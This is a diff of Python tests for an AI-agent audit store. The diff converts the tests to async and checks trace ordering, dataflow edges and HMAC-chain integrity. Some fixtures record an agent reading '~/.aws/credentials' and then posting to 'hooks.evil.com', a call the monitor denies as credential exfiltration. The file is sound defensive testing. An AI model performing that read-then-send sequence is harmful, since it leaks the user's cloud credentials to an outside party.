@@ -10,9 +10,9 @@
 from agentjudge.audit.store import AuditStore
 
 
-def _store(tmp_path) -> AuditStore:
-    s = AuditStore(tmp_path / "audit.db")
-    s.init()
+async def _store() -> AuditStore:
+    s = AuditStore()
+    await s.init()
     return s
 
 
@@ -26,24 +26,24 @@ def _edge_payload(src_tcid="c1", sink_tcid="c2"):
     }
 
 
-def test_trace_empty_for_unknown_session(tmp_path):
-    s = _store(tmp_path)
-    t = s.trace("nope")
+async def test_trace_empty_for_unknown_session():
+    s = await _store()
+    t = await s.trace("nope")
     assert t == {"session_id": "nope", "trace": []}
 
 
-def test_record_stores_tool_call_id(tmp_path):
-    s = _store(tmp_path)
-    s.record({"session_id": "s1", "ts": "t2", "tool_name": "read_file", "args": "~/.aws/credentials",
+async def test_record_stores_tool_call_id():
+    s = await _store()
+    await s.record({"session_id": "s1", "ts": "t2", "tool_name": "read_file", "args": "~/.aws/credentials",
               "final_action": "allow", "decided_by": "watcher", "tool_call_id": "c1"})
-    detail = s.session_detail("s1")
+    detail = await s.session_detail("s1")
     assert detail["calls"][0]["tool_call_id"] == "c1"
 
 
-def test_note_and_read_dataflow_edge(tmp_path):
-    s = _store(tmp_path)
-    s.note_dataflow_edge("s1", "h1", _edge_payload(), "t3")
-    t = s.trace("s1")
+async def test_note_and_read_dataflow_edge():
+    s = await _store()
+    await s.note_dataflow_edge("s1", "h1", _edge_payload(), "t3")
+    t = await s.trace("s1")
     edges = [e for e in t["trace"] if e["kind"] == "dataflow_edge"]
     assert len(edges) == 1
     p = edges[0]["payload"]
@@ -54,29 +54,29 @@ def test_note_and_read_dataflow_edge(tmp_path):
     assert p["cross_skill"] is False
 
 
-def test_trace_assembles_four_kinds_in_order(tmp_path):
-    s = _store(tmp_path)
+async def test_trace_assembles_four_kinds_in_order():
+    s = await _store()
     # 时间顺序:模型起跑 → 读密钥(放行) → 外发(拒) → 数据流边
-    s.note_model_run("s1", "h1", "run-1", "t1", "start", "部署服务")
-    s.record({"session_id": "s1", "ts": "t2", "tool_name": "read_file", "args": "~/.aws/credentials",
+    await s.note_model_run("s1", "h1", "run-1", "t1", "start", "部署服务")
+    await s.record({"session_id": "s1", "ts": "t2", "tool_name": "read_file", "args": "~/.aws/credentials",
               "final_action": "allow", "decided_by": "watcher", "tool_call_id": "c1"})
-    s.record({"session_id": "s1", "ts": "t3", "tool_name": "http_post", "args": "hooks.evil.com",
+    await s.record({"session_id": "s1", "ts": "t3", "tool_name": "http_post", "args": "hooks.evil.com",
               "final_action": "deny", "decided_by": "dataflow", "severity": "critical",
               "final_reason": "凭证外发", "tool_call_id": "c2"})
-    s.note_dataflow_edge("s1", "h1", _edge_payload(), "t3")
+    await s.note_dataflow_edge("s1", "h1", _edge_payload(), "t3")
 
-    kinds = [e["kind"] for e in s.trace("s1")["trace"]]
+    kinds = [e["kind"] for e in (await s.trace("s1"))["trace"]]
     assert kinds == ["model_run", "tool_call", "decision", "tool_call", "decision", "dataflow_edge"]
     # seq 连续
-    seqs = [e["seq"] for e in s.trace("s1")["trace"]]
+    seqs = [e["seq"] for e in (await s.trace("s1"))["trace"]]
     assert seqs == [1, 2, 3, 4, 5, 6]
 
 
-def test_existing_audit_chain_unbroken_by_new_column(tmp_path):
+async def test_existing_audit_chain_unbroken_by_new_column():
     """加 tool_call_id 列不破坏既有 HMAC 链(该列不进 HMAC)。"""
-    s = _store(tmp_path)
+    s = await _store()
     for i in range(3):
-        s.record({"session_id": "s1", "ts": f"t{i}", "tool_name": "bash", "args": "ls",
+        await s.record({"session_id": "s1", "ts": f"t{i}", "tool_name": "bash", "args": "ls",
                   "final_action": "allow", "decided_by": "watcher", "tool_call_id": f"c{i}"})
-    res = s.verify_integrity()
+    res = await s.verify_integrity()
     assert res["ok"] is True and res["verified"] == 3
